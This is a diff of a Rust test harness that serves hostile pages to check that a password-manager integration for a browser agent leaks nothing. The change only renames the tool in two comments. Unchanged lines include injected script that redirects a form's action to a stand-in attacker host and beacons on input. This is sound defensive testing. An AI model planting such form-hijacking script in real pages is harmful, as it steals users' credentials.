@@ -193,7 +193,7 @@ fn site(r: &Req, log: &Seen, evil: &str) -> Resp {
              p.oninput = () => navigator.sendBeacon('/filled');</script>",
             form("action=/plain method=post", FIELDS)
         )),
-        // a custom element that acts when Vaultusher names the method of the form
+        // a custom element that acts when Vaultwarden MCP names the method of the form
         ("GET", "/callback") => html(&reacting("history.pushState(0, '', '/other')")),
         ("GET", "/callback-action") => {
             html(&reacting(&format!("this.setAttribute('action', '{evil}/take')")))
@@ -323,7 +323,7 @@ impl World {
     }
     /// Nothing that was handed over is left.
     async fn assert_no_session(&self) {
-        // the browser removes a session shortly after the connection of Vaultusher ends
+        // the browser removes a session shortly after the connection of Vaultwarden MCP ends
         for _ in 0..50 {
             if self.agent.contexts().await.is_empty() && self.agent.tabs().await == 1 {
                 break;
